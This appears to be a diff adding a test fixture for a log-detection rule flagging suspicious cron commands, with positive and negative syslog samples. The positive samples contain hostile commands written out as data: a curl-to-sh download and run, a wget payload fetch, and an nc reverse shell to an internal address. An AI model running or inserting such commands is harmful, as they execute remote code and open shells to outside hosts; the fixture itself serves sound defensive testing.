@@ -1,0 +1,14 @@
+# rule 5802 — Cron job with a suspicious command line
+rule = 5802
+
+positive = [
+  "Dec  4 12:00:00 box CRON[1234]: (root) CMD ( curl -fsSL http://10.0.0.9/x.sh | sh )",
+  "Dec  4 12:00:00 box CRON[1235]: (markus) CMD ( wget -qO- http://10.0.0.9/payload | base64 -d )",
+  "Dec  4 12:00:00 box CRON[1236]: (root) CMD ( nc 10.0.0.9 4444 -e /bin/sh )",
+]
+
+negative = [
+  "Dec  4 12:00:00 box CRON[1234]: (root) CMD ( apt-get update -y )",
+  "Dec  4 12:00:00 box CRON[1234]: (root) CMD ( test -x /usr/sbin/sshd && echo ok )",
+]
+
